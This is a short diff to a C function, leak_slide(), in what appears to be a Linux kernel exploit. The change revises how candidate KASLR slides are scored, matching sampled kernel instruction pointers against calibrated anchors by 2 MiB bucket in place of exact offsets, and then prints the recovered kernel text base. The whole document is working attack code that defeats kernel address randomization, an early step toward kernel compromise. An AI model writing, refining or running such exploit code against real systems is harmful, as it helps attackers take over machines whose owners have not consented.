@@ -603,17 +603,20 @@ static int leak_slide(void)
             if (k == nc) { if (nc >= 256) continue; cand[nc++] = c; }
         }
     }
-    /* Score a candidate only by samples that land exactly on a calibrated
-     * anchor at that slide. Unlike the inherited per-anchor voting, this
-     * does not award false votes to neighbouring 2 MiB buckets. */
+    /* Score a candidate by kernel samples landing in any 2 MiB bucket that
+     * contains a calibrated munch anchor. The true slide captures the samples;
+     * a neighbouring slide shifts them into buckets without anchors. This
+     * avoids the inherited per-anchor voting that over-counted wrong slides. */
     for (k = 0; k < nc; k++) {
         score[k] = 0;
         for (i = 0; i < n; i++) {
-            uint64_t off;
+            uint64_t off, bucket;
             if ((rs[i].ip >> 40) != 0xffffffULL) continue;
             off = rs[i].ip - KIMAGE_TEXT_BASE - cand[k];
+            if (off > 0x40000000ULL) continue;
+            bucket = off & ~0x1fffffULL;
             for (h = 0; h < nhot; h++) {
-                if (off == hot[h]) { score[k]++; break; }
+                if (bucket == (hot[h] & ~0x1fffffULL)) { score[k]++; break; }
             }
         }
         if (score[k] > best) { second = best; best = score[k]; bs = cand[k]; }
@@ -626,7 +629,7 @@ static int leak_slide(void)
         return 0;
     }
     g_text = KIMAGE_TEXT_BASE + bs;
-    printf("[+] kaslr slide=0x%llx text=0x%llx anchor_hits=%d runner_up=%d samples=%d\n",
+    printf("[+] kaslr slide=0x%llx text=0x%llx bucket_hits=%d runner_up=%d samples=%d\n",
            (unsigned long long)bs, (unsigned long long)g_text, best, second, n);
     return 1;
 }
